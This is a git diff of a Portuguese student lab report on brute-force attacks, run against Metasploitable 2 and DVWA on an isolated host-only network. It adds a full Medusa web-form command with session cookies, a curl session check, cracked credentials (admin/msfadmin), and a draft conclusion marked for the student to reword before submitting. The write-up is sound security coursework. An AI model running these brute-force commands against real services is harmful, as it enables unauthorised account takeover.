@@ -34,7 +34,7 @@ rede real e da internet.
 - [x] VirtualBox 7.2.24 instalado, com as VMs **Kali Linux 2026.3** e **Metasploitable 2**.
 - [x] Rede host-only criada e configurada em ambas as VMs (adaptador "VirtualBox Host-Only Ethernet Adapter", rede `192.168.56.0/24`).
 - [x] Teste de conectividade entre as VMs (`ping`) — 0% de perda de pacotes.
-- [ ] DVWA configurado (na própria Metasploitable 2 ou em VM/container separado).
+- [x] DVWA configurado (nativo na própria Metasploitable 2, security level ajustado para "low").
 
 **IPs utilizados neste laboratório:**
 
@@ -147,24 +147,93 @@ Evidência: `images/07-medusa-ataque-ftp.png`
 
 ## 4. Ataque de Força Bruta em Formulário Web (DVWA)
 
-*(preencha com o que você realmente executou)*
+### 4.1 Preparação do ambiente DVWA
 
-Identificação dos campos do formulário de login (usuário, senha, nome dos parâmetros,
-mensagem de erro de login inválido) via inspeção do HTML/Burp/DevTools.
+A Metasploitable 2 já inclui o DVWA instalado em `http://192.168.56.101/dvwa/`.
+Login com as credenciais padrão (`admin` / `password`) e ajuste do nível de
+segurança para **low** em "DVWA Security", necessário para que o módulo de
+força bruta fique acessível sem proteções adicionais (CSRF token, etc.).
 
-```bash
-medusa -h <IP_DO_ALVO> -U wordlists/usuarios.txt -P wordlists/senhas.txt \
-  -M http -m DIR:/dvwa/login.php -m FORM:"username=^USER^&password=^PASS^&Login=Login" \
-  -m DENY_SIGNAL:"login.php"
+Evidências: `images/18-dvwa-login-inicial.png`, `images/19-dvwa-security-low.png`
+
+### 4.2 Identificação do formulário
+
+O DVWA possui um módulo dedicado — **"Brute Force"** — com um formulário de
+login que envia os dados via **GET**, na URL:
+
+```
+http://192.168.56.101/dvwa/vulnerabilities/brute/?username=<user>&password=<pass>&Login=Login
 ```
 
-> Ajuste os parâmetros do módulo `http`/`web-form` conforme a versão do Medusa e
-> a estrutura real do formulário do DVWA utilizado.
+Testando uma tentativa inválida manualmente, o formulário retorna a mensagem
+de erro:
 
-- Resultado observado:
-- Observações:
+```
+Username and password incorrect.
+```
 
-Evidência: `images/04-ataque-dvwa.png`
+Essa mensagem foi usada como sinal de falha (`DENY-SIGNAL`) para o Medusa.
+
+Evidência: `images/20-dvwa-brute-force-erro-login.png`
+
+### 4.3 Sessão e cookies
+
+Como o DVWA controla acesso por sessão (`PHPSESSID`) e nível de segurança por
+cookie (`security=low`), esses valores foram capturados via DevTools do
+navegador (Storage → Cookies) e passados manualmente ao Medusa:
+
+Evidência: `images/21-dvwa-cookies-devtools.png`
+
+> **Observação prática:** a sessão do PHP expira por inatividade. Em mais de
+> uma tentativa, o ataque falhou com `error code 302` (redirecionamento para
+> `login.php`) porque o `PHPSESSID` capturado já havia expirado no servidor.
+> A validação foi feita com `curl -i -b "security=low; PHPSESSID=..." <url>`
+> antes de cada tentativa, conferindo resposta `200 OK` (sessão válida) em
+> vez de `302 Found` (sessão expirada), e disparando o Medusa logo em
+> seguida, antes de nova expiração.
+
+### 4.4 Ataque com Medusa
+
+```bash
+medusa -h 192.168.56.101 -u admin -P senhas.txt -M web-form \
+  -m FORM:"/dvwa/vulnerabilities/brute/" \
+  -m FORM-DATA:"get?username=^USER^&password=^PASS^&Login=Login" \
+  -m DENY-SIGNAL:"Username and password incorrect" \
+  -m CUSTOM-HEADER:"Cookie: security=low; PHPSESSID=<valor_da_sessao>"
+```
+
+> A sintaxe exata das opções do módulo `web-form` varia entre versões do
+> Medusa. Para conferir as opções da versão instalada: `medusa -M web-form -q`.
+
+**Resultado observado:**
+
+```
+ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: msfadmin [SUCCESS]
+```
+
+- **Credencial válida encontrada:** `admin` / `msfadmin` — diferente da senha
+  padrão "de fábrica" do DVWA (`password`), e sim a senha customizada usada
+  em toda a Metasploitable 2 (reforçando o padrão de reuso de senha entre
+  serviços observado também no FTP e no SMB).
+- A credencial foi encontrada logo na primeira tentativa de senha testada.
+
+Evidência: `images/22-medusa-ataque-dvwa-sucesso.png`
+
+### 4.5 Validação de Acesso
+
+A credencial encontrada foi testada manualmente no próprio formulário de
+login do DVWA:
+
+```
+Usuário: admin
+Senha: msfadmin
+```
+
+**Resultado:** `"Welcome to the password protected area admin"` — login
+realizado com sucesso, confirmando que o resultado do Medusa era um
+verdadeiro positivo (e não um falso positivo da ferramenta de ataque).
+
+Evidência: `images/23-dvwa-acesso-validado.png`
 
 ## 5. Enumeração SMB e Password Spraying
 
@@ -277,13 +346,18 @@ Evidência: `images/17-smbclient-tmp-acesso-validado.png`
 
 ## 6. Validação de Acesso
 
-A validação de acesso para o cenário SMB está detalhada na seção **5.4**
-acima: a credencial `msfadmin:msfadmin`, encontrada via password spraying,
-foi usada com sucesso em `smbclient` para listar arquivos reais no
-compartilhamento `tmp` do alvo, confirmando o comprometimento.
+Resumo das validações realizadas em cada cenário:
 
-A validação de acesso para o cenário FTP (seção 3) e para o DVWA (seção 4)
-será adicionada conforme essas etapas forem concluídas.
+| Cenário | Credencial encontrada | Validação | Evidência |
+|---|---|---|---|
+| FTP | `msfadmin` / `msfadmin` | Credencial confirmada pelo próprio Medusa (`[SUCCESS]`) | `images/07-medusa-ataque-ftp.png` |
+| SMB | `msfadmin` / `msfadmin` | Acesso real a arquivos via `smbclient` no compartilhamento `tmp` | `images/17-smbclient-tmp-acesso-validado.png` |
+| DVWA (web) | `admin` / `msfadmin` | Login manual bem-sucedido no formulário, mensagem "Welcome to the password protected area admin" | `images/23-dvwa-acesso-validado.png` |
+
+> **Padrão observado:** a senha `msfadmin` se repete em praticamente todos os
+> serviços testados (FTP, SMB, aplicação web). Isso evidencia uma das piores
+> práticas de segurança: **reuso da mesma senha em múltiplos sistemas** — uma
+> única credencial vazada ou quebrada compromete toda a infraestrutura.
 
 ## 7. Conceitos
 
@@ -329,8 +403,39 @@ senhas prováveis (wordlist), em vez de combinações puramente aleatórias.
 
 ## 11. Conclusão
 
-*(escreva sua reflexão final: o que aprendeu, dificuldades encontradas,
-e a importância de testar isso apenas em ambientes autorizados)*
+> **Rascunho — revise e personalize com suas próprias palavras antes de entregar.**
+
+Este projeto permitiu colocar em prática, em um ambiente totalmente isolado e
+controlado, os principais conceitos de ataques de força bruta: identificação
+de serviços vulneráveis via nmap, criação e uso de wordlists, automação de
+tentativas de autenticação com o Medusa em três protocolos diferentes (FTP,
+SMB e HTTP), e a validação manual de cada credencial encontrada para
+confirmar que os resultados da ferramenta eram verdadeiros positivos.
+
+O achado mais relevante foi o **reuso da senha `msfadmin`** em praticamente
+todos os serviços da máquina-alvo — um erro de configuração extremamente
+comum (e perigoso) em ambientes reais, já que uma única credencial
+comprometida pode abrir as portas de toda a infraestrutura. Também chamou
+atenção a ausência de qualquer mecanismo de proteção contra força bruta
+(sem bloqueio de conta, sem rate limiting, sem MFA) em todos os serviços
+testados, e a permissão de sessão SMB anônima, que por si só já expôs
+compartilhamentos e contas de usuário sem necessidade de nenhuma credencial.
+
+A principal dificuldade prática foi lidar com a expiração de sessão do DVWA
+durante o ataque ao formulário web, o que exigiu capturar o cookie de sessão
+novamente e validar sua validade com `curl` antes de cada tentativa com o
+Medusa — um lembrete de que ataques a aplicações web autenticadas por sessão
+exigem atenção a esses detalhes operacionais.
+
+Por fim, reforço que todas as técnicas aqui demonstradas foram aplicadas
+**exclusivamente em máquinas virtuais próprias, isoladas em rede host-only,
+sem acesso à internet**. Usar essas mesmas técnicas contra sistemas reais
+sem autorização explícita é crime (no Brasil, tipificado pela Lei
+12.737/2012 — "Lei Carolina Dieckmann" — e pelo Marco Civil da Internet,
+além de poder se enquadrar em invasão de dispositivo informático conforme o
+Código Penal). O objetivo deste laboratório é exclusivamente educacional: 
+entender como esses ataques funcionam para saber como defender sistemas
+contra eles.
 
 ## Referências
 
